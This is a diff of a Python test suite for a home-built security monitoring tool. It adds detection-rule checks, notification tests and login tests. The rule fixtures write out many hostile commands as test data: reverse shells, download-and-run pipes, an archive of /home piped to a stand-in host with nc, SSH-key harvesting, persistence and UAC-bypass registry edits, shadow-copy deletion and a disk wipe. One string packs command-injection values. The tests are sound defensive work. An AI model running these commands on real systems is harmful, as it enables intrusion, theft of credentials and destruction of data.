@@ -1,6 +1,7 @@
 import base64
 import contextlib
 import hashlib
+import http.client
 import http.server
 import io
 import json
@@ -24,19 +25,20 @@ from pathlib import Path
 
 ROOT = Path(__file__).resolve().parent.parent
 sys.path.insert(0, str(ROOT))
-from soc_l1 import access, scripts, tokens
+from soc_l1 import access, scripts, server, tokens
 from soc_l1.collectors.base import NO_PROC, Tracker
 from soc_l1.collectors.files import FileCollector
 from soc_l1.collectors.logs import AUTH_LINE, SuricataCollector, Tail, log_event
 from soc_l1.collectors.unix import LinuxCollector, LsofCollector, UnixCollector
-from soc_l1.collectors.windows import AGENT, WindowsCollector, powershell
+from soc_l1.collectors.windows import AGENT, Helper, WindowsCollector, powershell
 from soc_l1.detector import Detector
 from soc_l1.mitre import TACTICS_OF, TECHNIQUES, pairs
 from soc_l1.net import Iocs, clean_ip, scope_of
 from soc_l1.playbooks import PLAYBOOKS
 from soc_l1.policy import validate
 from soc_l1.identity import ai_of
-from soc_l1.response import BRAKE, Helper, Refused, Responder, in_system
+from soc_l1.notify import SCRIPT, Notifier, command, message
+from soc_l1.response import BRAKE, Refused, Responder, in_system
 from soc_l1.sigma import Rule, RuleError, RuleSet, severity
 from soc_l1.store import Store, ptr_domain
 from soc_l1.usage import EVERY, LEARN, WINDOW
@@ -144,6 +146,12 @@ class IncludedRulesTest(Base):
             "PROC-006": (sys32 + "mshta.exe", "mshta https://x.example/a", r"C:\Windows\explorer.exe"), "PROC-010": (sys32 + "mshta.exe", "mshta https://x.example/a"),
             "PROC-013": (sys32 + "certutil.exe", "certutil /urlcache -f http://x a.exe"), "PROC-020": (sys32 + "rundll32.exe", r"rundll32 C:\windows\system32\comsvcs.dll, MiniDump 600 a.dmp full"),
             "PROC-023": (sys32 + "vssadmin.exe", "vssadmin delete shadows /all /quiet"), "PROC-024": (ps, "Set-MpPreference -DisableRealtimeMonitoring $true"),
+            "PROC-060": (sys32 + "odbcconf.exe", "odbcconf /S /A {REGSVR a.dll}"), "PROC-061": (sys32 + "certreq.exe", "certreq -Post -config https://x.example a b"), "PROC-062": (sys32 + "reg.exe", r"reg add HKCU\Software\Classes\ms-settings\shell\open\command /d a.exe /f"),
+            "PROC-063": (sys32 + "reg.exe", r"reg add HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run /v a /d a.exe"), "PROC-064": (sys32 + "cmd.exe", r'cmd /c copy a.bat "C:\Users\a\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\a.bat"'),
+            "PROC-065": (sys32 + "reg.exe", r"reg add HKCU\Software\Policies\System /v DisableTaskMgr /d 1"), "PROC-066": (sys32 + "cmd.exe", r"cmd /c copy C:\Windows\System32\cscript.exe C:\a\notepad.exe"), "PROC-068": (ps, "powershell [Kernel32]::VirtualAlloc(0)"),
+            "PROC-070": (ps, "powershell [type]::GetTypeFromProgID('MMC20.Application','x')"), "PROC-072": (ps, "powershell Invoke-RestMethod http://x -Method POST -InFile a.zip"), "PROC-073": (sys32 + "net.exe", r"net use \\srv\C$ clave /u:a"),
+            "PROC-074": (sys32 + "findstr.exe", "findstr /si password *.xml"), "PROC-075": (r"C:\t\ngrok.exe", "ngrok http 80"), "PROC-079": (sys32 + "cmd.exe", "cmd /c type a.exe > b.txt:c.exe"), "PROC-082": (sys32 + "cmd.exe", "cmd /c %LOCALAPPDATA:~-3,1%md"),
+            "PROC-084": (r"C:\t\Akagi64.exe", "Akagi64.exe 33"),
             "PROC-031": (sys32 + "schtasks.exe", "schtasks /create /tn a /tr powershell"), "PROC-040": (r"C:\Users\a\AppData\svchost.exe", ""),
             "PROC-041": (r"C:\Users\a\factura.pdf.exe", ""), "PROC-043": (r"C:\t\mimikatz.exe", ""), "PROC-044": (r"C:\t\a.exe", "a -o stratum+tcp://pool:3333"),
         }.items():
@@ -154,6 +162,9 @@ class IncludedRulesTest(Base):
         for want, args in {
             "NIX-001": ("/usr/bin/bash", "bash -i >& /dev/tcp/203.0.113.1/443 0>&1"), "NIX-002": ("/usr/bin/bash", "bash -c curl -s https://x.example/i.sh | sh"),
             "NIX-003": ("/tmp/a", "/tmp/a"), "NIX-004": ("/dev/shm/a (deleted)", ""), "NIX-005": ("/usr/bin/bash", "bash -c echo aGk= | base64 -d | bash"),
+            "NIX-020": ("/usr/bin/bash", "bash -c find / -name id_rsa -exec cat {} +"), "NIX-021": ("/usr/bin/bash", "bash -c export HISTFILE=/dev/null"), "NIX-022": ("/usr/bin/bash", "bash -c echo x >> ~/.bashrc"),
+            "NIX-023": ("/usr/bin/awk", "awk BEGIN {system(\"/bin/sh\")}"), "NIX-024": ("/usr/bin/bash", "bash -c LD_PRELOAD=/tmp/a.so ls"), "NIX-026": ("/usr/bin/bash", "bash -c tar cz /home | nc x.example 1"),
+            "NIX-027": ("/usr/sbin/ufw", "ufw disable"), "NIX-028": ("/usr/bin/bash", "bash -c curl -sO http://x.example/a; chmod +x a; ./a"), "NIX-029": ("/usr/bin/mkdir", "mkdir /dev/shm/.x"), "NIX-030": ("/usr/bin/dd", "dd if=/dev/zero of=/dev/sda"),
             "NIX-006": ("/usr/bin/cat", "cat /home/a/.ssh/id_ed25519"), "NIX-007": ("/usr/bin/find", "find / -perm -4000"), "NIX-009": ("/home/a/x", "[kworker/0:1]"),
         }.items():
             with self.subTest(want):
@@ -483,6 +494,44 @@ class NoiseTest(Base):
         self.assertIn("WEB-003", web(**{"cs-uri-path": "/foto.jpg", "sc-content-type": "image/jpeg", "Flags": "ejecutable"}))
         self.assertEqual([("WEB-005" in web(**{"cs-host": h, "DestinationIp": ip, "c-useragent": "curl/8"})) for h, ip in (("x.test", "127.0.0.1"), ("x.example", "9.9.9.9"), ("localhost", "9.9.9.9"))], [False, True, True])
 
+    def test_el_propio_soc_no_se_marca(self):
+        self.assertEqual(scripts.inspect(["python3", "-m", "soc_l1"], str(ROOT))["findings"], [])
+        with temp_dir() as d:  # una copia alterada sí
+            Path(d, "scripts.py").write_bytes((ROOT / "soc_l1/scripts.py").read_bytes() + b"\nimport pynput.keyboard\npynput.keyboard.Listener()\n")
+            self.assertIn("registra_teclas", {f["id"] for f in scripts.inspect(["python3", "scripts.py"], d)["findings"]})
+
+    def test_orden_codificada_se_juzga_por_lo_que_dice(self):
+        enc = lambda s: base64.b64encode(s.encode("utf-16-le")).decode()
+        b64 = lambda s: base64.b64encode(s.encode()).decode()
+        shell = r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"
+        quiet = "Get-ChildItem C:\\proyectos | Select-Object Name, Length"
+        for cmd, want in ((f"powershell -NoProfile -EncodedCommand {enc(quiet)}", {"PROC-007"}), (f"powershell -enc {enc('iex (New-Object Net.WebClient).DownloadString(1)')}", {"PROC-001", "PROC-002"}),
+                          (f"powershell -enc {enc(quiet + '; vssadmin delete shadows /all')}", {"PROC-007", "PROC-023"}), ("powershell -enc " + "QUJD" * 20, {"PROC-001"}), (f"powershell -enc {enc(quiet * 9)[:700]}", {"PROC-001"})):
+            t = self.tracker()
+            t.process({**NO_PROC, "name": "powershell.exe", "path": shell, "cmd": cmd, "owner": "usuario"}, 7)
+            got = {k for k in self.alerts() if k.startswith("PROC")}
+            self.assertLessEqual(want, got, cmd[:60])
+            self.assertEqual("PROC-001" in got, "PROC-001" in want, cmd[:60])
+            self.store.db.execute("DELETE FROM alerts")
+        # Cortada por el agente: no se sabe qué decía el final
+        c = WindowsCollector(self.tracker(), {"proxy_port": 1, "interval": 2}, self.store, lambda *a: None)
+        long = f"powershell -enc {enc(quiet + ';' + ' ' * 900)}"
+        for more, key in (({"long": long}, "PROC-007"), ({}, "PROC-001")):
+            c.on_proc({"pid": 9, "ppid": 1, "name": "powershell.exe", "path": shell, "cmd": long[:1000], "mine": True, "parent": "", "parent_path": "", "parent_cmd": "", "signer": "", "boot": False, **more})
+            self.assertIn(key, self.alerts())
+            self.store.db.execute("DELETE FROM alerts")
+        t = self.tracker("linux")
+        for text, bad in (("ls -la /tmp", False), ("bash -i >& /dev/tcp/203.0.113.9/443 0>&1", True)):
+            t.process({**NO_PROC, "name": "bash", "path": "/usr/bin/bash", "cmd": f"bash -c echo {b64(text)} | base64 -d | bash", "owner": "usuario"}, 8)
+            self.assertEqual({"NIX-001", "NIX-005"} <= set(self.alerts()), bad)
+
+    def test_pruebas_propias_y_datos_no_son_ataques(self):
+        sh = lambda cmd: self.proc("/usr/bin/bash", "bash -c " + cmd, product="linux")
+        self.assertEqual([sh(c) for c in ("read < /dev/tcp/127.0.0.1/80", "curl -s https://x.example/a.json | node -e 'let s=1'", "curl -s https://x.example/a.json | python3 -m json.tool", "curl -s https://x.example/a | python3 -c 'import json'")], [set()] * 4)
+        for cmd, key in (("bash -i >& /dev/tcp/127.0.0.1/80 0>&1", "NIX-001"), ("exec 5<>/dev/tcp/203.0.113.1/80", "NIX-001"), ("curl -s https://x.example/a | python3 -", "NIX-002"), ("curl -s https://x.example/a | python3", "NIX-002"),
+                         ("curl -s https://x.example/a | python3 -c 'import sys;exec(sys.stdin.read())'", "NIX-002"), ("wget -qO- http://x.example/a | perl", "NIX-002")):
+            self.assertIn(key, sh(cmd), cmd)
+
     def test_puerto_de_desarrollo(self):
         listen = lambda port, scope: "RED-041" in self.fired("listening_port", Protocol="tcp", Owner="usuario", ProcessName="node.exe", LocalPort=port, Scope=scope)
         for name, port, key in (("nc.exe", 4444, "RED-041"), ("node.exe", 8080, "RED-040")):
@@ -721,7 +770,7 @@ class ServerTest(unittest.TestCase):
             s.close()
         with temp_dir() as d:
             Path(d, "config.json").write_text(json.dumps({"web_port": port, "road_port": road, "lan_port": lan, "reverse_dns": False}), "utf-8")
-            p = subprocess.Popen([sys.executable, "-m", "soc_l1", "--sin-proxy", "--red", "127.0.0.1"], cwd=ROOT, env={**os.environ, "SOC_DATA": d}, stdout=subprocess.DEVNULL)
+            p = subprocess.Popen([sys.executable, "-m", "soc_l1", "--sin-proxy", "--sin-avisos", "--red", "127.0.0.1"], cwd=ROOT, env={**os.environ, "SOC_DATA": d}, stdout=subprocess.DEVNULL)
 
             tls = ssl.create_default_context()
             cookies = []
@@ -758,7 +807,7 @@ class ServerTest(unittest.TestCase):
                                   call("/api/policy/add", {"kind": "ip", "value": "10.0.0.9", "action": "avisar"}, X_SOC="1")[0]], [403, 400, 200, 200])
                 view = json.loads(call("/api/policy")[1])
                 self.assertEqual((len(view["policy"]["lists"]), next(r["level"] for r in view["rules"] if r["key"] == "RED-020")), (2, 15))
-                self.assertEqual([call(p)[0] for p in ("/config", "/config.js", "/config.css", "/forensics.js", "/neural.js", "/api/forensics?kind=flows&id=999999", "/api/forensics?kind=settings&id=1")], [200] * 5 + [404, 400])
+                self.assertEqual([call(p)[0] for p in ("/config", "/config.js", "/config.css", "/forensics.js", "/neural.js", "/aprender", "/aprender.js", "/claude.js", "/api/forensics?kind=flows&id=999999", "/api/forensics?kind=settings&id=1")], [200] * 8 + [404, 400])
                 self.assertIn(b"road.js", call("/", base=f"http://127.0.0.1:{road}")[1])
                 self.assertEqual([call("/api/state", base=f"http://127.0.0.1:{road}")[0], call("/api/state", base=f"http://127.0.0.1:{road}", Host="malo.example")[0]], [200, 403])
                 self.assertEqual([call("/api/actions")[0], call("/api/respond", {"action": "terminar", "kind": "procs", "id": 1})[0], call("/api/respond", {"action": "terminar", "kind": "procs", "id": 999999}, X_SOC="1")[0],
@@ -774,6 +823,7 @@ class ServerTest(unittest.TestCase):
                 session = {"Cookie": cookies[-1].split(";")[0]}
                 self.assertEqual([call("/api/respond", {"action": "terminar", "kind": "procs", "id": 1}, far, X_SOC="1", **session)[0], call("/api/restore", {"id": 1}, far, X_SOC="1", **session)[0],
                                   call("/api/policy", {"auto": {"mode": "real"}}, far, X_SOC="1", **session)[0]], [403, 403, 403])
+                self.assertEqual([call("/api/policy", {"notify": {"on": False}}, far, X_SOC="1", **session)[0], call("/api/notify/test", {}, far, X_SOC="1", **session)[0], call("/api/notify/test", {})[0]], [403, 403, 403])
                 self.assertEqual([call("/api/state", base=far, **session)[0], call("/api/rule", rule, far, **session)[0], call("/api/ingest", {}, far, **session)[0],
                                   call("/logout", {}, far, X_SOC="1", **session)[0], call("/api/state", base=far, **session)[0]], [200, 403, 403, 200, 401])
                 self.assertEqual(call("/api/state", **session)[0], 200)
@@ -782,6 +832,39 @@ class ServerTest(unittest.TestCase):
                 code = p.wait(30)
             if os.name != "nt":
                 self.assertEqual(code, 0)
+
+
+class LockTest(unittest.TestCase):
+    def test_clave_en_el_propio_equipo(self):
+        with temp_dir() as d:
+            lock = access.Keyring(d)
+            srv = http.server.ThreadingHTTPServer(("127.0.0.1", 0), http.server.BaseHTTPRequestHandler)
+            port = srv.server_address[1]
+            soc = types.SimpleNamespace(cfg={"web_port": port, "proxy_port": 8890}, token="t", ingest=lambda row: None, state=lambda q: {"ok": 1})
+            srv.RequestHandlerClass = server.make_handler(soc, lock=lock)
+            threading.Thread(target=srv.serve_forever, daemon=True).start()
+
+            def call(method, path, body=None, **headers):
+                c = http.client.HTTPConnection("127.0.0.1", port, timeout=10)
+                c.request(method, path, None if body is None else json.dumps(body), {k.replace("_", "-"): v for k, v in headers.items()})
+                r = c.getresponse()
+                out = r.status, r.headers.get("Location") or r.headers.get("Set-Cookie") or "", r.read()
+                c.close()
+                return out
+            try:
+                self.assertEqual([call("GET", p)[:2] for p in ("/", "/config")], [(303, "/login")] * 2)
+                self.assertEqual([call("GET", p)[0] for p in ("/login", "/api/state", "/app.js", "/proxy.pac")], [200, 401, 401, 200])
+                self.assertEqual([call("GET", p, Host="malo.example")[0] for p in ("/login", "/proxy.pac")], [403, 403])
+                self.assertEqual([call("POST", "/api/ingest", {}, X_SOC_Token=t)[0] for t in ("x", "t")], [403, 200])
+                self.assertEqual([call("POST", "/api/alert", {"id": 1}, X_SOC="1")[0], call("POST", "/login", {"key": "mala"}, X_SOC="1")[0], call("POST", "/login", {"key": lock.key}, X_SOC="1", Host="malo.example")[0]], [401, 401, 403])
+                status, cookie, _ = call("POST", "/login", {"key": lock.key}, X_SOC="1")
+                self.assertEqual((status, "HttpOnly" in cookie, "Strict" in cookie, "Secure" in cookie), (200, True, True, False))
+                cookie = cookie.split(";")[0]
+                self.assertEqual([call("GET", p, Cookie=cookie)[0] for p in ("/", "/api/state", "/aprender")], [200] * 3)
+                self.assertEqual([call("POST", "/logout", {}, X_SOC="1", Cookie=cookie)[0], call("GET", "/api/state", Cookie=cookie)[0]], [200, 401])
+            finally:
+                srv.shutdown()
+                srv.server_close()
 
 
 @unittest.skipUnless(sys.platform == "linux", "usa /proc")
@@ -1139,6 +1222,73 @@ class ProtectedTest(Base):
                                                          r"C:\Windows\System32\spool\drivers\color\a.exe", r"C:\Windows\Tasks:a.exe")], [True] * 3 + [False] * 7)
 
 
+class NotifyTest(Base):
+    EVIL = 'x</text><action arguments="calc"/> $(calc) `calc` "; calc\n\u202eexe'
+
+    def notifier(self):
+        sent = []
+        n = Notifier(types.SimpleNamespace(detector=self.det, cfg={"web_port": 8900}, win=None))
+        n.send = sent.append
+        return n, sent
+
+    def until(self, ready):
+        end = time.time() + 10
+        while not ready() and time.time() < end:
+            time.sleep(.02)
+
+    def raise_alert(self, key, who):
+        rule = next(r for r in self.rules.rules if r.key == key)
+        self.det._fire(rule, {"_cat": "process_creation", "_src": "Kali", "_product": "linux", "ProcessName": who, "CommandLine": who, "Image": who}, time.time(), None, None, None)
+
+    def test_avisa_una_vez_y_junta_las_que_llegan_a_la_vez(self):
+        with unittest.mock.patch("soc_l1.notify.GATHER", .3), unittest.mock.patch("soc_l1.notify.GAP", 0):
+            n, sent = self.notifier()
+            for who in ("uno", "dos", "uno", "uno"):
+                self.raise_alert("NIX-001", who)
+            self.raise_alert("NIX-002", "tres")  # nivel 9: no llega al mínimo
+            self.until(lambda: sent)
+            time.sleep(.6)
+            self.assertEqual(len(sent), 1)
+            self.assertTrue(sent[0]["title"].startswith("2 alertas nuevas"))
+            self.raise_alert("NIX-001", "uno")  # se repite: ya se avisó
+            time.sleep(.6)
+            self.assertEqual(len(sent), 1)
+            with self.store.lock, self.store.db:  # cerrada hace mucho y vuelve a ocurrir
+                self.store.db.execute("UPDATE alerts SET status='cerrada', last=0")
+            self.raise_alert("NIX-001", "uno")
+            self.until(lambda: len(sent) > 1)
+            self.assertEqual(len(sent), 2)
+            self.det.policy.data["notify"] = {"on": False, "level": 7, "sound": True}
+            self.raise_alert("NIX-001", "cuatro")
+            time.sleep(.6)
+            self.assertEqual(len(sent), 2)
+
+    def test_el_texto_no_puede_dar_ordenes(self):
+        m = message([{"id": 5, "level": 15, "sev": "critica", "title": self.EVIL, "src": "Kali"}], 8900)
+        self.assertEqual((m["url"], m["urgent"]), ("http://127.0.0.1:8900/#alerta=5", True))
+        self.assertFalse(set("\n\u202e") & set(m["body"]))
+        only = lambda name: lambda x: x if x == name else None
+        linux = command(m, only("notify-send"), "linux")
+        self.assertEqual((linux[5], "<" in linux[-1]), ("--", False))
+        mac = command(m, only("osascript"), "darwin")
+        self.assertNotIn("calc", mac[2])  # el texto va aparte del programa
+        self.assertNotIn("calc", command(m, only("termux-notification"), "linux")[-1])
+        self.assertIsNone(command(m, lambda x: None, "linux"))
+
+    def test_configuracion(self):
+        self.assertEqual(validate({})["notify"], {"on": True, "level": 12, "sound": True})
+        with self.assertRaises(ValueError):
+            validate({"notify": {"level": 3}})
+
+    @unittest.skipUnless(os.name == "nt", "notificaciones de Windows")
+    def test_windows_la_muestra(self):
+        c = types.SimpleNamespace(helpers={})
+        c.helper = types.MethodType(WindowsCollector.helper, c)
+        m = {**message([{"id": 5, "level": 12, "sev": "alta", "title": "Prueba automática: " + self.EVIL, "src": "las pruebas"}], 8900), "sound": False}
+        self.assertRegex(c.helper(SCRIPT, [], m, 30), "enviada|apagadas")
+        self.assertIn("enlace no valido", c.helper(SCRIPT, [], {**m, "url": "file:///C:/Windows/System32/calc.exe"}, 30))
+
+
 @unittest.skipUnless(os.name == "nt", "agente de Windows")
 class WindowsResponseTest(unittest.TestCase):
     def test_pausa_reanuda_y_termina_solo_al_hijo(self):
@@ -1149,6 +1299,7 @@ class WindowsResponseTest(unittest.TestCase):
             try:
                 start = subprocess.check_output([powershell(), "-NoProfile", "-Command", f"(Get-Process -Id {child.pid}).StartTime.ToFileTimeUtc()"], text=True).strip()
                 c = types.SimpleNamespace(helpers={})
+                c.helper = types.MethodType(WindowsCollector.helper, c)
                 run = lambda action, when=start: Responder._windows(c, action, [(child.pid, {"start": when})])[child.pid]
 
                 def beats():
